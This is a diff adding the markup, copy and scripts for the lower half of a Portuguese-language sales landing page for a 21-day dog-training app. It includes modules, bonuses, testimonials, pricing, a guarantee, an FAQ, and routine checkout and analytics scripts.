+      <p class="kicker">Como funciona</p>
+      <h2 style="margin-top:12px">Primeiro perceber o cão. <span class="tc">Depois vem a obediência.</span></h2>
+    </div>
+    <div class="pilares">
+      <div class="pilar rev">
+        <div class="topo-m"><div class="ic"><svg class="icone"><use href="#i-lupa"/></svg></div><h3>Perceber<small>o que ele ganha com aquilo</small></h3></div>
+        <p>O cão quase nunca desobedece por maldade. Muitas vezes faz o que lhe dá mais jeito naquele momento: cheiro, comida, brincadeira ou atenção. A aplicação ensina-te a ler o motivo e a usá-lo a teu favor.</p>
+      </div>
+      <div class="pilar rev">
+        <div class="topo-m"><div class="ic"><svg class="icone"><use href="#i-petisco"/></svg></div><h3>Recompensar<small>quando ele acerta</small></h3></div>
+        <p>Marcas o acerto com um «isso!» e dás o petisco na hora. O cão começa a perceber que fazer o que pedes vale a pena. O reforço positivo costuma dar resultados mais rápidos e com menos stress do que o castigo.</p>
+      </div>
+      <div class="pilar rev">
+        <div class="topo-m"><div class="ic"><svg class="icone"><use href="#i-casa"/></svg></div><h3>Arrumar a casa<small>para ele não errar</small></h3></div>
+        <p>Regras iguais para todos os que vivem contigo. Se o cão ouve «senta» numa hora e «quieto» noutra, ninguém sai a ganhar. A aplicação dá-te o guião para toda a família.</p>
+      </div>
+    </div>
+    <div class="frase-wrap rev">
+      <img class="ilus-inline ilus-petisco" src="assets/imagens/ilus-petisco.webp" alt="" aria-hidden="true">
+      <p class="frase">A obediência constrói-se com paciência.<br><span>E com repetição.</span><svg><use href="#traco"/></svg></p>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== PLANO 21 DIAS ============================== -->
+<section>
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">O plano</p>
+      <h2 style="margin-top:12px" class="tit-ilus">Em 21 dias, <span class="tc">o teu cão obedece-te</span><img class="ilus-caminhando" src="assets/imagens/ilus-caminhando.webp" alt="" aria-hidden="true"></h2>
+      <p class="lead">Não precisas de treinos de uma hora. Precisas de constância: 10 minutos por dia, divididos em sessões de 3 a 5 minutos. A aplicação diz-te o que fazer em cada dia, e tu só tens de seguir.</p>
+    </div>
+    <div class="semanas">
+      <div class="semana rev" style="--c:var(--terracota)"><div class="dias">Dias 1 a 7</div><div class="nome">Semana 1</div><div class="foco">Conexão e base</div><div class="desc">O «isso!», a atenção, o senta, o deita e o «livre». É aqui que ele começa a perceber que treinar contigo é bom.</div><span class="pill">Em casa</span></div>
+      <div class="semana rev" style="--c:var(--oliva)"><div class="dias">Dias 8 a 14</div><div class="nome">Semana 2</div><div class="foco">Controlo e rotina</div><div class="desc">Fica, vem, solta, deixa e o tapete à porta. Começas a pedir em sítios diferentes e com distrações.</div><span class="pill">Em casa</span></div>
+      <div class="semana rev" style="--c:var(--terracota-2)"><div class="dias">Dias 15 a 21</div><div class="nome">Semana 3</div><div class="foco">Vida real</div><div class="desc">Rua, visitas, porta e novos ambientes. É aqui que ele deixa de fazer figuras à frente dos outros.</div><span class="pill">Fora de casa</span></div>
+      <div class="semana rev" style="--c:var(--verde-escuro)"><div class="dias">Dias 7, 14 e 21</div><div class="nome">Checklist</div><div class="foco">De progresso</div><div class="desc">No fim de cada semana vês o que já está firme e o que precisa de mais repetição. Se não cumpriu, repetes o dia.</div><span class="pill">Para marcar</span></div>
+    </div>
+    <p class="sem-nota">O plano não faz milagres. Se aplicares 10 minutos por dia, vais notar diferença na primeira semana. Se não aplicares, o cão continua igual e tu também.</p>
+
+    <div class="raca-tit rev">
+      <p class="kicker">Todas as raças</p>
+      <h3 style="margin-top:8px">O corpo do cão muda o treino. <span class="tc">O plano muda com ele.</span></h3>
+      <p class="raca-lead">Do Teckel ao Pastor Alemão, do Beagle ao Serra da Estrela. E se o teu já tiver anos e nunca tiver aprendido nada, melhor: os cães adultos também aprendem.</p>
+    </div>
+    <div class="janelas rev">
+      <div class="janela"><span class="rot">Coluna e articulações</span><h3>Movimento sim, salto não</h3><p>Rampa em vez de salto, colo com as duas mãos, treino ao nível do chão. E os sinais de dor que não devem esperar pelo veterinário.</p></div>
+      <div class="janela"><span class="rot">Pescoço e trela</span><h3>Peitoral em vez de coleira</h3><p>A coleira aperta o pescoço e estraga o passeio. A aplicação ensina-te a trela frouxa mesmo que ele puxe como um trator.</p></div>
+      <div class="janela"><span class="rot">Nariz de caçador</span><h3>A recompensa tem de valer mais do que o cheiro</h3><p>Cães que seguem rasto negociam contigo. Petisco que compensa, sessões curtas e jogos de faro para o cansar sem stress.</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== O QUE TEM DENTRO ============================== -->
+<section style="background:var(--creme-2)">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">O que está lá dentro</p>
+      <h2 style="margin-top:12px">Oito módulos. <span class="tc">Tudo explicado.</span></h2>
+      <p class="lead">Está escrito para quem nunca adestrou um cão. Sem termos técnicos, com exemplos concretos e passos para fazeres hoje mesmo.</p>
+    </div>
+    <div class="dentro-grid">
+      <div class="modulo rev"><span class="n">01</span><h3>Começa em 15 minutos</h3><p>Não precisas de ler tudo antes. Três passos e fazes o primeiro treino ainda hoje.</p></div>
+      <div class="modulo rev"><span class="n">02</span><h3>Percebe o teu cão</h3><p>Porque é que ele te ignora, o que a linguagem corporal quer dizer e os três erros mais comuns de quem está a começar.</p></div>
+      <div class="modulo rev"><span class="n">03</span><h3>Os sete comandos</h3><p>Senta, deita, fica, vem, solta, deixa e atenção. Passo a passo, com os erros comuns e dicas para cachorros.</p></div>
+      <div class="modulo rev"><span class="n">04</span><h3>Os oito problemas mais chatos</h3><p>Xixi em casa, latido, trela, saltos, destruição, chorar sozinho, morder as mãos e sofá. Cada um com a sua solução.</p></div>
+      <div class="modulo rev"><span class="n">05</span><h3>Plano de 21 dias</h3><p>O guião dia a dia. Abres, fazes e marcas.</p></div>
+      <div class="modulo rev"><span class="n">06</span><h3>Quando ir ao veterinário</h3><p>Sinais que não deves ignorar e como escolher um profissional.</p></div>
+      <div class="modulo rev"><span class="n">07</span><h3>O combinado da família</h3><p>Uma folha para toda a casa usar as mesmas palavras. Deixa de haver um que manda «senta» e outro que diz «toma».</p></div>
+      <div class="modulo destaque rev"><span class="n">08</span><h3>Tudo sobre o teu cão</h3><p>O corpo e o treino (coluna, articulações, peso, dentes, orelhas e pele), o temperamento de cada raça, mitos, manuseamento sem stress, o colo certo, petiscos, o cachorro, checklist de cuidados e as perguntas mais comuns.</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== COMANDOS E PROBLEMAS ============================== -->
+<section class="pratica">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">A parte prática</p>
+      <h2 style="margin-top:12px">Do senta ao passeio descansado. <span class="tc">Sem filmes.</span></h2>
+      <p class="sub" style="margin-top:16px">Do primeiro «senta» ao passeio em que ele anda ao teu lado.</p>
+    </div>
+    <div class="cats rev">
+      <span class="cat"><b>7</b>Comandos base</span>
+      <span class="cat"><b>8</b>Problemas do dia a dia</span>
+      <span class="cat"><b>21</b>Dias de roteiro</span>
+      <span class="cat"><b>9</b>Capítulos sobre o cão</span>
+    </div>
+    <div class="galeria">
+      <div class="card prob rev"><img src="assets/imagens/foto-pular.jpg" alt="Cão sentado em vez de saltar" loading="lazy"><div><span class="tag">Problema</span><h4>Saltar para as pessoas</h4><p class="mac">Cumprimentar com as quatro patas no chão</p></div></div>
+      <div class="card prob rev"><img src="assets/imagens/foto-guia.jpg" alt="Cão a passear com a trela frouxa" loading="lazy"><div><span class="tag">Problema</span><h4>Puxar na trela</h4><p class="mac">Trela frouxa e passeio sem puxões</p></div></div>
+      <div class="card prob rev"><img src="assets/imagens/foto-xixi.jpg" alt="Cão no tapete higiénico" loading="lazy"><div><span class="tag">Problema</span><h4>Xixi no lugar errado</h4><p class="mac">Limpar, prevenir e ensinar onde é</p></div></div>
+      <div class="card prob rev"><img src="assets/imagens/foto-latido.jpg" alt="Cão a olhar pela janela" loading="lazy"><div><span class="tag">Problema</span><h4>Latido excessivo</h4><p class="mac">Campainha, janela e visitas</p></div></div>
+      <div class="card rev"><img src="assets/imagens/foto-vem.jpg" alt="Cão a atender ao chamado" loading="lazy"><div><span class="tag">Comando</span><h4>Vem (o chamado)</h4><p class="mac">Seis fases, de casa à trela longa</p></div></div>
+      <div class="card rev"><img src="assets/imagens/foto-deixa.jpg" alt="Cão a treinar o deixa" loading="lazy"><div><span class="tag">Comando</span><h4>Deixa</h4><p class="mac">Para não pegar no que cai ao chão</p></div></div>
+      <div class="card rev"><img src="assets/imagens/foto-senta.jpg" alt="Cão a aprender o senta" loading="lazy"><div><span class="tag">Comando</span><h4>Senta</h4><p class="mac">A base de quase tudo</p></div></div>
+      <div class="card rev"><img src="assets/imagens/foto-fica.jpg" alt="Cão a treinar o fica à porta" loading="lazy"><div><span class="tag">Comando</span><h4>Fica</h4><p class="mac">Com tabela de progresso</p></div></div>
+      <div class="card rev"><img src="assets/imagens/foto-solta.jpg" alt="Cão a fazer a troca do solta" loading="lazy"><div><span class="tag">Comando</span><h4>Solta</h4><p class="mac">Troca justa, sem puxar</p></div></div>
+      <div class="card prob rev"><img src="assets/imagens/foto-sozinho.jpg" alt="Cão a descansar na sua cama" loading="lazy"><div><span class="tag">Problema</span><h4>Chorar sozinho</h4><p class="mac">Saídas e chegadas mais calmas</p></div></div>
+    </div>
+    <p class="deslize">Desliza para ver mais →</p>
+    <div class="rec-extra rev">
+      <div><svg class="icone"><use href="#i-lista"/></svg><span><b>Passo a passo</b> numerado, do gesto à palavra</span></div>
+      <div><svg class="icone"><use href="#i-alvo"/></svg><span><b>Como saber</b> que ele aprendeu e quando aumentar a dificuldade</span></div>
+      <div><svg class="icone"><use href="#i-alerta"/></svg><span><b>Erros comuns</b> e o que fazer quando não resulta</span></div>
+      <div><svg class="icone"><use href="#i-pata"/></svg><span><b>Dica para cachorros</b> em cada comando</span></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== PARA QUEM ============================== -->
+<section class="quem">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <h2>Isto serve para ti? <span class="tc">Vê as duas listas.</span></h2>
+    </div>
+    <div class="quem-grid">
+      <div class="lista-box rev">
+        <h3>É para ti que...</h3>
+        <ul class="checks">
+          <li>Tens um cão que te ignora, puxa a trela, ladra ao mínimo barulho ou faz xixi dentro de casa</li>
+          <li>Vives em casa ou apartamento e já ouviste queixas dos vizinhos</li>
+          <li>Trabalhas fora e chegas a casa sem paciência para treinos de uma hora</li>
+          <li>Tens um cão de qualquer raça, cachorro ou adulto, pequeno ou grande</li>
+          <li>Já gastaste dinheiro em treinadores ou brinquedos e não viste resultado</li>
+          <li>Queres um cão que se comporte em casa, na rua e com visitas</li>
+        </ul>
+      </div>
+      <div class="lista-box nao rev">
+        <h3>Não é para ti que...</h3>
+        <ul class="checks">
+          <li>Achas normal o cão mandar em casa e na tua vida</li>
+          <li>Queres resolver isto com estrangulador, choque ou gritaria</li>
+          <li>Tens um cão que morde ou ameaça pessoas; nesse caso procura primeiro um profissional</li>
+          <li>Preferes pagar 60 € por sessão de treinador em vez de 14,90 € uma vez</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== BÓNUS ============================== -->
+<section>
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">Se comprares hoje</p>
+      <h2 style="margin-top:12px">Levas três bónus <span class="tc">que valem mais do que a aplicação</span></h2>
+      <p class="lead">Foram feitos para resolver o que ainda fica de fora do plano principal.</p>
+    </div>
+    <div class="bonus-grid">
+      <article class="bonus rev">
+        <span class="fita">Bónus 1</span>
+        <div class="img"><div class="mini-capa"><span class="mk">Bónus</span><span class="mt">20 Brincadeiras <i>para Apartamento</i></span><img class="mi" src="assets/imagens/ilus-bonus-bolinha.webp" alt="" aria-hidden="true"><span class="mf"></span></div></div>
+        <div class="txt">
+          <h3>20 Brincadeiras para Apartamento</h3>
+          <p>Para gastar a energia do cão sem sair de casa e sem ele demolir o sofá. Funciona mesmo num T1.</p>
+          <ul><li>Brincadeiras de farejar e de procurar</li><li>Cavar no lugar certo, com cobertor e caixa</li><li>Jogos que cansam a cabeça, sem saltos</li></ul>
+        </div>
+      </article>
+      <article class="bonus rev">
+        <span class="fita">Bónus 2</span>
+        <div class="img"><div class="mini-capa"><span class="mk">Bónus</span><span class="mt">Lista de <i>Acessórios Certos</i></span><img class="mi" src="assets/imagens/ilus-bonus-sacola.webp" alt="" aria-hidden="true"><span class="mf"></span></div></div>
+        <div class="txt">
+          <h3>Lista de Acessórios Certos</h3>
+          <p>Deixa de comprar coisas que o cão ignora. A lista tem só o que vale a pena: peitoral, trela, tapete de lamber e brinquedos que servem para treinar.</p>
+          <ul><li>Peitoral, trela longa e bolsinha de petisco</li><li>Tapete de lamber, brinquedos de farejar e caixa</li><li>O que comprar e o que podes dispensar</li></ul>
+        </div>
+      </article>
+      <article class="bonus rev">
+        <span class="fita">Bónus 3</span>
+        <div class="img"><div class="mini-capa"><span class="mk">Bónus</span><span class="mt">Kit de Treino <i>para Imprimir</i></span><img class="mi" src="assets/imagens/ilus-bonus-calendario.webp" alt="" aria-hidden="true"><span class="mf"></span></div></div>
+        <div class="txt">
+          <h3>Kit de Treino para Imprimir</h3>
+          <p>Para quem gosta de ter o plano à vista: calendário para o frigorífico, cartões com os comandos e diário de treino.</p>
+          <ul><li>Calendário dos 21 dias para o frigorífico</li><li>Cartões com o resumo dos 7 comandos</li><li>Diário de treino para anotar os avanços</li></ul>
+        </div>
+      </article>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== PROVA ============================== -->
+<!-- ============================== PROVA ============================== -->
+<section class="prova">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">Quem já comprou</p>
+      <h2 style="margin-top:12px">Conversas de quem já comprou <span class="tc">e já vive mais descansado</span></h2>
+      <p class="lead">Estes são prints de clientes. Cada cão é diferente, mas todos começaram no mesmo ponto: donos sem saber o que fazer.</p>
+    </div>
+  </div>
+  <div class="prova-marquee" aria-label="Depoimentos de clientes">
+    <div class="prova-track">
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-01-crop.png" alt="Conversa de WhatsApp de Marta S."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-02-crop.png" alt="Conversa de WhatsApp de Rui P."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-03-crop.png" alt="Conversa de WhatsApp de Ana C."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-04-crop.png" alt="Conversa de WhatsApp de Sofia M."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-05-crop.png" alt="Conversa de WhatsApp de Tiago F."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-06-crop.png" alt="Conversa de WhatsApp de Cátia R."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-07-crop.png" alt="Conversa de WhatsApp de Bruno M."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-08-crop.png" alt="Conversa de WhatsApp de Inês P."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-09-crop.png" alt="Conversa de WhatsApp de Pedro S."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-10-crop.png" alt="Conversa de WhatsApp de Carla F."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-11-crop.png" alt="Conversa de WhatsApp de Miguel A."></figure>
+      <figure class="print"><img src="assets/imagens/depoimentos/pet-12-crop.png" alt="Conversa de WhatsApp de Rita L."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-01-crop.png" alt="Conversa de WhatsApp de Marta S."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-02-crop.png" alt="Conversa de WhatsApp de Rui P."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-03-crop.png" alt="Conversa de WhatsApp de Ana C."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-04-crop.png" alt="Conversa de WhatsApp de Sofia M."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-05-crop.png" alt="Conversa de WhatsApp de Tiago F."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-06-crop.png" alt="Conversa de WhatsApp de Cátia R."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-07-crop.png" alt="Conversa de WhatsApp de Bruno M."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-08-crop.png" alt="Conversa de WhatsApp de Inês P."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-09-crop.png" alt="Conversa de WhatsApp de Pedro S."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-10-crop.png" alt="Conversa de WhatsApp de Carla F."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-11-crop.png" alt="Conversa de WhatsApp de Miguel A."></figure>
+      <figure class="print" aria-hidden="true"><img src="assets/imagens/depoimentos/pet-12-crop.png" alt="Conversa de WhatsApp de Rita L."></figure>
+    </div>
+  </div>
+  <div class="container">
+    <p class="prova-nota">Resultados individuais. Cada cão aprende ao seu ritmo.</p>
+  </div>
+</section>
+
+<!-- ============================== OFERTA ============================== -->
+<section class="oferta" id="oferta">
+  <div class="container">
+    <div class="oferta-card rev">
+      <span class="etiqueta">Última chamada</span>
+      <h2>Tudo isto por <span class="tc">menos do que uma pizza</span></h2>
+      <ul class="inclui">
+        <li><svg class="icone"><use href="#i-check"/></svg><span><b>Aplicação de Adestramento para Cães</b> completa</span><span class="tipo">Principal</span></li>
+        <li><svg class="icone"><use href="#i-check"/></svg><span><b>Plano de 21 Dias</b> com checklist</span><span class="tipo">Principal</span></li>
+        <li><svg class="icone"><use href="#i-check"/></svg><span>20 Brincadeiras para Apartamento</span><span class="tipo">Bónus 1</span></li>
+        <li><svg class="icone"><use href="#i-check"/></svg><span>Lista de Acessórios Certos</span><span class="tipo">Bónus 2</span></li>
+        <li><svg class="icone"><use href="#i-check"/></svg><span>Kit de Treino para Imprimir</span><span class="tipo">Bónus 3</span></li>
+      </ul>
+      <div class="preco">
+        <div class="de">Em vez de <s>197 €</s>, pagas apenas</div>
+        <div class="valor"><small>€</small>14<span class="cent">,90</span></div>
+        <div class="pag">Acesso imediato no teu telemóvel · um treinador leva 60 € por sessão</div>
+      </div>
+      <div class="vital">
+        <svg class="icone"><use href="#i-infinito"/></svg>
+        <div><b>Paga uma vez. Fica teu para sempre.</b><span>Sem mensalidade, sem assinatura e sem truques. O preço de hoje não volta.</span></div>
+      </div>
+      <a href="#" class="btn js-comprar">Quero o meu cão obediente <svg class="icone"><use href="#i-seta"/></svg></a>
+      <p class="urgencia">Quando este lote acabar, o preço volta a 37 €. Avisado ficas tu.</p>
+      <div class="btn-nota">
+        <span><svg class="icone"><use href="#i-cadeado"/></svg>Compra segura</span>
+        <span><svg class="icone"><use href="#i-raio"/></svg>Acesso imediato</span>
+        <span><svg class="icone"><use href="#i-escudo"/></svg>7 dias de garantia</span>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== GARANTIA ============================== -->
+<section>
+  <div class="container">
+    <div class="garantia-box rev">
+      <img class="ilus ilus-garantia" src="assets/imagens/ilus-garantia.webp" alt="" aria-hidden="true">
+      <div class="medalha" aria-hidden="true">
+        <svg viewBox="0 0 160 160">
+          <path d="M80 4l12 10 15-4 7 14 16 3 1 16 13 9-5 15 8 14-11 11 1 16-15 5-5 15-16-1-11 11-14-8-15 5-9-13-16-1-3-16-14-7 4-15-10-12 10-12-4-15 14-7 3-16 16-1 9-13 15 5z" fill="#5F6E4F"/>
+          <circle cx="80" cy="80" r="50" fill="none" stroke="#F7DFCF" stroke-width="3" stroke-dasharray="4 6"/>
+          <text x="80" y="90" text-anchor="middle" font-family="Bricolage Grotesque, Segoe UI, sans-serif" font-weight="800" font-size="58" fill="#F6F1E7">7</text>
+          <text x="80" y="113" text-anchor="middle" font-family="DM Sans, Segoe UI, sans-serif" font-weight="700" font-size="12" letter-spacing="2" fill="#F7DFCF">DIAS</text>
+        </svg>
+      </div>
+      <div>
+        <h2>Experimenta durante 7 dias. <span class="tc">Se não gostares, devolvo-te o dinheiro.</span></h2>
+        <p>Usa a aplicação, faz os primeiros treinos e vê como o teu cão reage. Se não gostares, pedes o reembolso dentro de 7 dias e recebes os 14,90 € de volta. Não precisas de explicar nada.</p>
+        <p class="sem">Ficas com o cão que tens ou com o cão que queres ter</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== FAQ ============================== -->
+<section style="background:var(--creme-2)">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">Dúvidas</p>
+      <h2 style="margin-top:12px">Perguntas <span class="tc">frequentes</span></h2>
+    </div>
+    <div class="faq">
+      <details class="rev"><summary>Serve para cachorro e para adulto?</summary><p>Serve. Se o teu cão já tem anos e nunca aprendeu nada, ainda mais razão para começares hoje. A aplicação foi pensada para qualquer raça e qualquer idade.</p></details>
+      <details class="rev"><summary>Nunca adestrei um cão. Consigo aplicar?</summary><p>Se sabes ler e tens 10 minutos por dia, consegues. Está tudo escrito em português simples. Abres, lês o primeiro passo e fazes.</p></details>
+      <details class="rev"><summary>Quanto tempo por dia preciso?</summary><p>Cerca de 10 minutos, divididos em sessões de 3 a 5 minutos. Se não tens 10 minutos por dia para o teu cão, é porque ainda não percebeste o quanto ele te está a custar.</p></details>
+      <details class="rev"><summary>Moro em apartamento. Funciona?</summary><p>Funciona bem em apartamento. Quase todo o treino começa dentro de casa. A aplicação trata dos latidos à campainha, do xixi em dias de chuva, da rampa e dos jogos de faro em espaços pequenos.</p></details>
+      <details class="rev"><summary>Serve para cães de qualquer raça e porte?</summary><p>Do Chihuahua ao Pastor Alemão, do Beagle ao Serra da Estrela. Quando o tamanho do cão muda alguma coisa, como a comida, o colo ou a rampa, a aplicação adapta o plano.</p></details>
+      <details class="rev"><summary>Ele pode continuar a subir para o sofá e para a cama?</summary><p>Pode continuar, desde que seja pela rampa e sem saltar. A aplicação ensina-te a treinar isso. Se preferires que ele não suba, também te mostra como fazer.</p></details>
+      <details class="rev"><summary>Em 21 dias o meu cão vai estar educado?</summary><p>Em 21 dias vais ter uma base sólida e um cão que já cumpre os comandos principais. Se não fizeres o plano, ao fim de 21 dias tens o mesmo cão de hoje.</p></details>
+      <details class="rev"><summary>Já tentei de tudo e não funcionou. Isto é diferente?</summary><p>Se já tentaste de tudo, é provável que te tenha faltado um plano. Isto é um plano com ordem, não mais um vídeo solto no YouTube. Se não funcionar contigo, pedes o dinheiro de volta.</p></details>
+      <details class="rev"><summary>Porque é tão barato?</summary><p>Porque é digital e porque quero que chegue ao maior número de cães possível. Um treinador cobra 60 € por sessão; aqui pagas 14,90 € uma vez.</p></details>
+      <details class="rev"><summary>Como acedo à aplicação?</summary><p>Depois do pagamento recebes a ligação. Abres no telemóvel, guardas no ecrã inicial e usas como qualquer aplicação. Não precisas de descarregar nada da loja. Os três bónus já estão lá dentro.</p></details>
+      <details class="rev"><summary>Tem mensalidade?</summary><p>Não. Pagas 14,90 € uma vez e o acesso é teu para sempre. Sem assinatura e sem cobranças mensais.</p></details>
+      <details class="rev"><summary>Funciona no meu telemóvel?</summary><p>Funciona em Android, iPhone, tablet e computador. Se abre páginas na internet, funciona.</p></details>
+      <details class="rev"><summary>O meu cão morde ou rosna. A aplicação resolve?</summary><p>Se morde ou rosna a sério, o primeiro passo é um veterinário ou um especialista em comportamento. A aplicação tem uma parte dedicada a esses sinais, mas não substitui quem te vê o cão.</p></details>
+      <details class="rev"><summary>A aplicação substitui o veterinário?</summary><p>Não. É material educativo e não substitui o veterinário nem um profissional de comportamento.</p></details>
+      <details class="rev"><summary>E se não gostar?</summary><p>Tens 7 dias para pedir o reembolso e recebes os 14,90 € de volta. O risco fica do meu lado. O que arriscas é continuares com o mesmo cão.</p></details>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== FINAL ============================== -->
+<section class="final">
+  <div class="container">
+    <img class="ilus-pata rev" src="assets/imagens/ilus-pata.webp" alt="" aria-hidden="true">
+    <h2 class="rev">Daqui a três semanas podes ter um cão que te obedece. <span class="tc">Vais ter isso ou mais uma desculpa?</span></h2>
+    <div class="mao rev">A decisão leva 10 minutos. <span>O arrependimento dura mais.</span></div><br>
+    <a href="#oferta" class="btn rev">Quero a aplicação por 14,90 € <svg class="icone"><use href="#i-seta"/></svg></a>
+    <div class="btn-nota rev">
+      <span><svg class="icone"><use href="#i-raio"/></svg>Acesso imediato</span>
+      <span><svg class="icone"><use href="#i-infinito"/></svg>Acesso vitalício</span>
+      <span><svg class="icone"><use href="#i-escudo"/></svg>7 dias de garantia</span>
+    </div>
+    <p class="ps rev">P.S. Se estás à espera do momento certo, ele não costuma aparecer. O melhor dia era ontem. Hoje ainda dá. Antes de o preço voltar aos 37 €.</p>
+  </div>
+</section>
+
+<footer>
+  <div class="container">
+    <p class="marca">Educar com respeito <span>·</span> cuidar com calma</p>
+    <p>Material exclusivamente educativo. Não substitui o acompanhamento do médico-veterinário ou de um profissional de comportamento animal. Cada cão aprende no seu ritmo, e o conteúdo não é promessa de resultado.</p>
+    <p>© 2026 · Todos os direitos reservados.</p>
+  </div>
+</footer>
+
+<div class="barra" id="barra">
+  <div class="p"><small>Paga 1x · vitalício</small>14,90 €</div>
+  <a href="#oferta" class="btn">Quero o meu</a>
+</div>
+<div class="aviso-toast" id="toast" role="status"></div>
+
+<script>
+  // Quando o checkout existir, cole o link aqui e todos os botões de compra passam a usá-lo.
+  const CHECKOUT_URL = 'https://pay.solucaopro.com/V4NME';
+
+  const toast = document.getElementById('toast');
+  document.querySelectorAll('.js-comprar').forEach(btn => {
+    btn.addEventListener('click', e => {
+      if (CHECKOUT_URL) { const u = new URL(CHECKOUT_URL); new URLSearchParams(location.search).forEach((v, k) => u.searchParams.set(k, v)); btn.href = u.toString(); return; }
+      e.preventDefault();
+      toast.textContent = 'Checkout ainda não configurado (versão local de teste).';
+      toast.classList.add('on');
+      clearTimeout(toast._t);
+      toast._t = setTimeout(() => toast.classList.remove('on'), 2800);
+    });
+  });
+
+  // Barra fixa no telemóvel: aparece depois do topo e some na secção de oferta
+  const barra = document.getElementById('barra');
+  const hero = document.querySelector('.hero');
+  const oferta = document.getElementById('oferta');
+  let passouHero = false, naOferta = false;
+  const atualizarBarra = () => barra.classList.toggle('on', passouHero && !naOferta);
+  new IntersectionObserver(([e]) => { passouHero = !e.isIntersecting; atualizarBarra(); }).observe(hero);
+  new IntersectionObserver(([e]) => { naOferta = e.isIntersecting; atualizarBarra(); }).observe(oferta);
+
+  // Revelar ao rolar
+  const obs = new IntersectionObserver(entradas => {
+    entradas.forEach(en => { if (en.isIntersecting) { en.target.classList.add('vis'); obs.unobserve(en.target); } });
+  }, { threshold: 0.12 });
+  document.querySelectorAll('.rev').forEach(el => obs.observe(el));
+
+  // Ampliar ecrãs
+  document.querySelectorAll('.app-tela, .print').forEach(fig => {
+    fig.addEventListener('click', () => {
+      const z = document.createElement('div');
+      z.className = 'zoom';
+      z.innerHTML = `<img src="${fig.querySelector('img').src}" alt="">`;
+      z.addEventListener('click', () => z.remove());
+      document.body.appendChild(z);
+    });
+  });
+  document.addEventListener('keydown', e => { if (e.key === 'Escape') document.querySelector('.zoom')?.remove(); });
+</script>
+<script>(function(){var fire=function(){try{var E="https://painel.arkka.com.br/api/analytics/collect",S="adestramento-salsicha",K="_ark_sid",sid=sessionStorage.getItem(K);if(!sid){sid="xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g,function(c){var r=Math.random()*16|0;return(c==="x"?r:r&3|8).toString(16)});sessionStorage.setItem(K,sid)}var q=new URLSearchParams(location.search);fetch(E,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({session_id:sid,page_url:location.href,referrer:document.referrer||void 0,utm_source:q.get("utm_source")||void 0,utm_medium:q.get("utm_medium")||void 0,utm_campaign:q.get("utm_campaign")||void 0,utm_content:q.get("utm_content")||void 0,utm_term:q.get("utm_term")||void 0,screen_width:screen.width,screen_height:screen.height,language:navigator.language,project_slug:S}),keepalive:true}).catch(function(){})}catch(e){}};if("requestIdleCallback" in window){requestIdleCallback(fire,{timeout:3000});}else{setTimeout(fire,1500);}})();</script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"cb43b143d91347ec9db00079749cc71c","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
